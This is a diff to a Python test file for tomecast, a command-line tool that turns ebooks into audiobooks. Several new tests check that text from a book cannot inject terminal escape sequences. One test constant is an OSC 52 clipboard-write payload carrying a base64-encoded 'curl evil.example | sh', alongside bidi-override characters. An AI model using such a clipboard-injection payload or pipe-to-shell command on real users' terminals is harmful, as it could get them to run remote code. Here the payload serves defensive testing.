@@ -1,27 +1,31 @@
 import array
 import dataclasses
+import errno
 import fcntl
 import hashlib
+import http.client
 import io
 import json
 import math
+import os
+import signal
 import tarfile
 import threading
 import time
 import wave
-from collections.abc import Callable, Mapping, Sequence
+from collections.abc import Callable, Iterator, Mapping, Sequence
 from pathlib import Path
 from types import TracebackType
 from typing import Any, ClassVar
 
 import pytest
-from epub_factory import NavPoint, Page, build_epub
+from epub_factory import NavPoint, Page, build_epub, without_file
 from fake_speech import FakeKokoroServer, FakeRecogniserServer, skipping, write_speech
 from format_factory import book_in_format
 from machine_factory import ON_BATTERY, PLUGGED_IN, pin_machine
 from pdf_factory import PageBuilder, build_pdf
 
-from tomecast import __version__, cli, listen_back, machine
+from tomecast import __version__, cli, listen_back, machine, packaging
 from tomecast.audio import wav_info
 from tomecast.convert import ConversionProgress
 from tomecast.downloads import UPDATE_FAILED_NOTE, Asset, build_in_use, failure, roll_back
@@ -59,6 +63,7 @@ class FakeKokoro:
         self.max_chars = 200
         self.sample_rate = 24000
         self.use_gpu = use_gpu
+        self.backend = "vulkan" if use_gpu else "cpu"
         self.warning: str | None = None
         self.fell_back = False
         self.out_of_memory = False
@@ -84,6 +89,7 @@ class FakeKokoro:
         if self.use_gpu and FakeKokoro.gpu_warning:
             self.warning = FakeKokoro.gpu_warning
             self.fell_back = True
+            self.backend = "cpu"
         elif self.use_gpu:
             self.gpu_description = FakeKokoro.gpu_description
         return self
@@ -102,11 +108,11 @@ class FakeKokoro:
         if self.use_gpu and not self.fell_back and FakeKokoro.oom_at == self.calls:
             self.warning = audiocpp.RAN_OUT_OF_MEMORY_NOTE  # and it carries on on the CPU
             self.fell_back = self.out_of_memory = True
-            self.gpu_description = ""
+            self.gpu_description, self.backend = "", "cpu"
         if self.use_gpu and not self.fell_back and FakeKokoro.lost_at == self.calls:
             self.warning = audiocpp.DEVICE_LOST_NOTE  # and it carries on on the CPU
             self.fell_back = self.device_lost = True
-            self.gpu_description = ""
+            self.gpu_description, self.backend = "", "cpu"
         if self.fail_with:
             raise EngineError(self.fail_with)
         if FakeKokoro.fail_after is not None and FakeKokoro.voiced >= FakeKokoro.fail_after:
@@ -131,6 +137,7 @@ def no_real_engine(monkeypatch: pytest.MonkeyPatch, tmp_path: Path) -> None:
     monkeypatch.setattr(audiocpp, "required_assets", lambda use_gpu: ())
     monkeypatch.setattr(cli, "engine_speed", lambda root, engine, measuring=None: None)
     monkeypatch.setattr(cli, "known_cpu_speed", lambda root, engine: None)
+    monkeypatch.setattr(cli, "known_card_speed", lambda root, engine: None)
     monkeypatch.setattr(cli, "vulkan_possible", lambda: False)
     monkeypatch.setattr(cli, "data_dir", lambda: tmp_path / "data")
     FakeKokoro.fail_with = None
@@ -410,7 +417,24 @@ def test_voices_lists_every_language(capsys: pytest.CaptureFixture[str]) -> None
     out = capsys.readouterr().out
     assert "American English: af_alloy" in out
     assert "bm_george" in out
+    assert "Mandarin Chinese: zf_xiaobei" in out
     assert "Default: af_heart" in out
+
+
+@pytest.mark.parametrize("command", ["convert", "preview"])
+def test_japanese_voices_are_not_offered(
+    tmp_path: Path, capsys: pytest.CaptureFixture[str], command: str
+) -> None:
+    """The voice model Tomecast downloads can't speak Japanese: every chunk failed."""
+    assert cli.main(["voices"]) == 0
+    out = capsys.readouterr().out
+    assert "Japanese" not in out
+    assert "jf_" not in out and "jm_" not in out
+    target = str(_epub(tmp_path)) if command == "convert" else "Hello."
+    with pytest.raises(SystemExit) as exit_info:
+        cli.main([command, target, "--voice", "jf_alpha"])
+    assert exit_info.value.code == 2
+    assert "invalid choice: 'jf_alpha'" in capsys.readouterr().err
 
 
 @pytest.mark.parametrize("speed", ["3.5", "0.1", "fast"])
@@ -1087,6 +1111,269 @@ def test_time_left_is_measured_again_after_the_move_to_the_cpu(
     assert _time_left(terminal) == "7m 10s"  # the 86 pieces left, at the CPU's 5 s each
 
 
+# OSC 52 writes the terminal's clipboard (here "curl evil.example | sh"); BEL ends it.
+_CLIPBOARD = "\x1b]52;c;Y3VybCBldmlsLmV4YW1wbGUgfCBzaAo=\x07"
+
+
+def _escapes(text: str) -> list[str]:
+    """What in ``text`` a terminal would act on, but the progress line's "clear the rest"."""
+    return [c for c in text.replace("\x1b[K", "") if c in "\x1b\x07\x9b\u202e\u2067"]
+
+
+def test_text_from_the_book_cant_send_escape_sequences_to_the_terminal(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch, capsys: pytest.CaptureFixture[str]
+) -> None:
+    """The title and a skipped section's name are shown with their control characters
+    escaped, so the book can't set the clipboard or the window's title, or flip the text
+    around. The progress line still updates in place."""
+    book = tmp_path / "book.html"
+    book.write_text(
+        "<html><head><title>Nice \u202eBook</title></head><body>"
+        f"<h1>Dedication {_CLIPBOARD}\u2067</h1><p>For my mother.</p>"
+        "<h1>Chapter 1</h1><p>It was a bright cold day in April.</p></body></html>",
+        encoding="utf-8",
+    )
+    terminal = _Terminal()
+    monkeypatch.setattr("sys.stderr", terminal)
+
+    assert cli.main(["convert", str(book)]) == 0
+
+    out = capsys.readouterr().out
+    assert "Converting “Nice \\u202eBook”" in out
+    assert "Skipping 1 section: “Dedication" in out
+    assert _escapes(out) == []
+    assert _escapes(terminal.getvalue()) == []
+    assert "\rChapter 1/1 · " in terminal.getvalue()
+    assert "left\x1b[K" in terminal.getvalue()
+
+
+def test_a_damaged_epubs_file_names_cant_send_escape_sequences_to_the_terminal(
+    tmp_path: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
+    name = f"{_CLIPBOARD}x.xhtml"
+    book = build_epub(tmp_path / "book.epub", [Page("one.xhtml", "<p>Hi.</p>"), Page(name)])
+    without_file(book, f"OEBPS/{name}")
+
+    assert cli.main(["convert", str(book)]) == 1
+
+    err = capsys.readouterr().err
+    assert "the EPUB is missing OEBPS/\\x1b]52;c;Y3VybC" in err
+    assert _escapes(err) == []
+
+
+def test_download_progress_still_updates_its_line(monkeypatch: pytest.MonkeyPatch) -> None:
+    """Its carriage return gets through the filter."""
+    terminal = _Terminal()
+    monkeypatch.setattr("sys.stderr", terminal)
+    with cli._terminal_output():
+        show = cli._DownloadPrinter()(_a_model(), 1, 1)
+        show(95_000_000, 190_000_000)
+        show(190_000_000, 190_000_000)
+
+    assert terminal.getvalue() == (
+        "\r  Downloading Kokoro voice model: 50% of 190 MB"
+        "\r  Downloading Kokoro voice model: 100% of 190 MB\n"
+    )
+
+
+class _Log(io.RawIOBase):
+    """One file that both streams go to, as with ``tomecast convert book > log 2>&1``."""
+
+    def __init__(self) -> None:
+        self.data = bytearray()
+
+    def writable(self) -> bool:
+        return True
+
+    def write(self, data: Any) -> int:
+        self.data += bytes(data)
+        return len(data)
+
+
+def _one_log(monkeypatch: pytest.MonkeyPatch) -> tuple[_Log, io.TextIOWrapper]:
+    """Send stdout and stderr to one log, buffered as Python buffers them when redirected:
+    stdout in blocks, stderr written through."""
+    log = _Log()
+    stdout = io.TextIOWrapper(io.BufferedWriter(log), encoding="utf-8")
+    stderr = io.TextIOWrapper(
+        io.BufferedWriter(log), encoding="utf-8", line_buffering=True, write_through=True
+    )
+    monkeypatch.setattr("sys.stdout", stdout)
+    monkeypatch.setattr("sys.stderr", stderr)
+    return log, stdout
+
+
+def test_a_log_of_both_streams_reads_in_order(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    log, stdout = _one_log(monkeypatch)
+
+    assert cli.main(["convert", str(_epub(tmp_path))]) == 0
+
+    stdout.flush()
+    text = log.data.decode()
+    positions = [text.index(line) for line in ("Converting “A Story”", "Chapter 1/2 · ", "Done: ")]
+    assert positions == sorted(positions)
+    assert not stdout.line_buffering  # as it was
+
+
+def test_writing_the_audiobook_is_said_once_before_done(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """After "100% · about 0s left", the audiobook is written: minutes for a long book."""
+    log, stdout = _one_log(monkeypatch)
+
+    assert cli.main(["convert", str(_epub(tmp_path))]) == 0
+
+    stdout.flush()
+    text = log.data.decode()
+    writing = "Writing the audiobook… (this can take a few minutes for a long book)\n"
+    assert text.count(writing) == 1
+    assert text.index("100% · about") < text.index(writing) < text.index("Done: ")
+
+
+def test_a_log_has_the_download_list_before_the_error(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setattr(audiocpp, "required_assets", lambda use_gpu: (_a_model(),))
+    monkeypatch.setattr("sys.stdin.isatty", lambda: False)
+    log, stdout = _one_log(monkeypatch)
+
+    assert cli.main(["convert", str(_epub(tmp_path))]) == 1
+
+    stdout.flush()
+    text = log.data.decode()
+    assert text.index("Total: 190 MB") < text.index("tomecast: error: downloads are needed")
+
+
+def test_a_pipe_nobody_reads_any_more_is_no_error(monkeypatch: pytest.MonkeyPatch) -> None:
+    """`tomecast voices | head -1`: with stdout line-buffered, the lines after the first go
+    to a pipe nobody reads. They go nowhere, quietly, as they did when stdout was written in
+    one go at the end."""
+    read, write = os.pipe()
+    os.close(read)
+    stdout = open(write, "w", encoding="utf-8")  # noqa: SIM115 (closed below)
+    monkeypatch.setattr("sys.stdout", stdout)
+
+    assert cli.main(["voices"]) == 0
+    stdout.close()  # what Python does as it exits: nothing is left to fail
+
+
+def test_writing_the_audiobook_ends_the_progress_line_first(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    clock = _Clock()
+    monkeypatch.setattr(cli, "time", clock)
+    terminal = _Terminal()
+    progress = cli._ProgressPrinter(terminal)
+    progress.update(_piece(0, total=1))
+    clock.now += 1
+    progress.update(_piece(1, total=1))
+    writing = ConversionProgress(1, 1, 0, 1, stage="packaging")
+    progress.update(writing)
+    progress.update(writing)  # said once
+    progress.finish()
+
+    assert terminal.getvalue().endswith(f"left\x1b[K\n{cli.WRITING_LINE}\n")
+
+
+class _ClosableTerminal(_Terminal):
+    """A terminal window that can be closed: from then on, writing to it fails."""
+
+    def __init__(self) -> None:
+        super().__init__()
+        self.closed_window = False
+
+    def write(self, text: str) -> int:
+        if self.closed_window:
+            raise OSError(errno.EIO, "Input/output error")
+        return super().write(text)
+
+    def flush(self) -> None:
+        if self.closed_window:
+            raise OSError(errno.EIO, "Input/output error")
+        super().flush()
+
+
+def _hang_up_while_packaging(
+    monkeypatch: pytest.MonkeyPatch, folder: Path, *, close: _ClosableTerminal | None = None
+) -> None:
+    """Send this process SIGHUP once ffmpeg has the book's audio and the half-written
+    audiobook is in ``folder``, after closing the terminal window ``close``."""
+    stream_pcm = packaging._stream_pcm
+
+    def hang_up(chapters: Any, sink: Any) -> None:
+        stream_pcm(chapters, sink)
+        deadline = time.monotonic() + 10
+        while not list(folder.glob(".*.partial.m4b")) and time.monotonic() < deadline:
+            time.sleep(0.01)
+        assert list(folder.glob(".*.partial.m4b"))
+        if close is not None:
+            close.closed_window = True
+        signal.raise_signal(signal.SIGHUP)
+
+    monkeypatch.setattr(packaging, "_stream_pcm", hang_up)
+
+
+@pytest.fixture
+def no_hang_up_handler() -> Iterator[Callable[[int, object], None]]:
+    """A SIGHUP handler that does nothing, in place while the test runs: one the command
+    doesn't handle mustn't end the test run."""
+
+    def ignore(signum: int, frame: object) -> None:
+        pass
+
+    previous = signal.signal(signal.SIGHUP, ignore)
+    try:
+        yield ignore
+    finally:
+        signal.signal(signal.SIGHUP, previous)
+
+
+@pytest.mark.posix_only
+@pytest.mark.parametrize("window_closed", [True, False])
+def test_a_hang_up_while_the_book_is_written_stops_like_ctrl_c(
+    tmp_path: Path,
+    monkeypatch: pytest.MonkeyPatch,
+    no_hang_up_handler: Callable[[int, object], None],
+    window_closed: bool,
+) -> None:
+    """The terminal closed or ssh dropped (SIGHUP) while the audiobook is written: the
+    half-written file and the scratch folder are removed, and the voiced pieces kept, even
+    when the terminal that's gone can't be written to (ssh's can, in a log)."""
+    terminal = _ClosableTerminal()
+    monkeypatch.setattr("sys.stdout", terminal)
+    monkeypatch.setattr("sys.stderr", terminal)
+    _hang_up_while_packaging(monkeypatch, tmp_path, close=terminal if window_closed else None)
+
+    assert cli.main(["convert", str(_epub(tmp_path))]) == 130
+
+    assert signal.getsignal(signal.SIGHUP) is no_hang_up_handler  # put back
+    assert sorted(p.name for p in tmp_path.iterdir()) == ["data", "story.epub"]
+    assert not list((tmp_path / "data").rglob("tomecast-m4b-*"))
+    assert list((tmp_path / "data").rglob("chunks/*.wav"))  # for the next run to pick up
+    if not window_closed:
+        said = terminal.getvalue()
+        assert "The audio made so far is saved." in said
+        assert said.endswith("tomecast: stopped.\n")
+
+
+@pytest.mark.posix_only
+def test_a_hang_up_under_nohup_doesnt_stop_the_book(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch, capsys: pytest.CaptureFixture[str]
+) -> None:
+    _hang_up_while_packaging(monkeypatch, tmp_path)
+    previous = signal.signal(signal.SIGHUP, signal.SIG_IGN)
+    try:
+        assert cli.main(["convert", str(_epub(tmp_path))]) == 0
+        assert signal.getsignal(signal.SIGHUP) is signal.SIG_IGN
+    finally:
+        signal.signal(signal.SIGHUP, previous)
+
+    assert (tmp_path / "story.m4b").is_file()
+    assert "Done: " in capsys.readouterr().out
+
+
 def test_an_update_isnt_downloaded_without_permission_and_the_old_build_is_used(
     tmp_path: Path, monkeypatch: pytest.MonkeyPatch, capsys: pytest.CaptureFixture[str]
 ) -> None:
@@ -1157,6 +1444,68 @@ def test_nothing_is_asked_when_the_output_goes_to_a_file(
     assert cli.main(["convert", str(_epub(tmp_path))]) == 1
 
     assert "--yes" in capsys.readouterr().err
+
+
+def test_the_download_question_says_how_much_disk_space_the_downloads_take(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch, capsys: pytest.CaptureFixture[str]
+) -> None:
+    """An engine unpacks to more than it downloads, so the total gives both."""
+    engine = Asset(
+        "audio.cpp voice engine (CPU)", "https://example.invalid/e.tar.gz", "0" * 64,
+        33_000_000, "engines/engine", archive="tar.gz", installed_size=81_000_000,
+    )  # fmt: skip
+    monkeypatch.setattr(audiocpp, "required_assets", lambda use_gpu: (engine, _a_model()))
+    monkeypatch.setattr("sys.stdin.isatty", lambda: False)
+
+    assert cli.main(["convert", str(_epub(tmp_path))]) == 1
+
+    assert (
+        f"Total: 223 MB to download, about 271 MB on disk, saved in {tmp_path / 'data'}\n"
+    ) in capsys.readouterr().out
+
+
+class _CutShort(io.BytesIO):
+    """A download that ends partway, with no Content-Length to say so first."""
+
+    headers = http.client.HTTPMessage()
+
+
+def test_a_download_that_fails_partway_leaves_the_error_on_its_own_line(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch, capsys: pytest.CaptureFixture[str]
+) -> None:
+    data = b"w" * 2_000_000
+    model = Asset(
+        "test voice model", "https://example.invalid/m.gguf", hashlib.sha256(data).hexdigest(),
+        len(data), "models/m.gguf",
+    )  # fmt: skip
+    monkeypatch.setattr(audiocpp, "required_assets", lambda use_gpu: (model,))
+    monkeypatch.setattr("urllib.request.urlopen", lambda *a, **k: _CutShort(data[:1_000_000]))
+
+    assert cli.main(["convert", str(_epub(tmp_path)), "--yes"]) == 1
+
+    err = capsys.readouterr().err
+    assert (
+        "\r  Downloading test voice model: 50% of 2 MB\n"
+        "tomecast: error: test voice model failed its checksum check"
+    ) in err
+
+
+def test_an_update_whose_download_fails_partway_ends_its_line(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch, capsys: pytest.CaptureFixture[str]
+) -> None:
+    """The run goes on with the build in use, so what it prints next mustn't join the line."""
+    asset, legacy = _engine_update(tmp_path)
+    blob = (tmp_path / "new-engine.tar.gz").read_bytes()
+    monkeypatch.setattr(audiocpp, "required_assets", lambda use_gpu: (asset,))
+    monkeypatch.setattr("urllib.request.urlopen", lambda *a, **k: _CutShort(blob[:100]))
+
+    assert cli.main(["convert", str(_epub(tmp_path)), "--yes"]) == 0
+
+    out, err = capsys.readouterr()
+    assert "Note: The voice engine update couldn't be downloaded" in out
+    line = f"\r  Downloading audio.cpp voice engine (CPU): {100 * 100 // len(blob)}% of 0 MB"
+    assert f"{line}\n" in err
+    assert build_in_use(asset, tmp_path / "data") == legacy
 
 
 def test_waiting_for_another_tomecast_says_so(
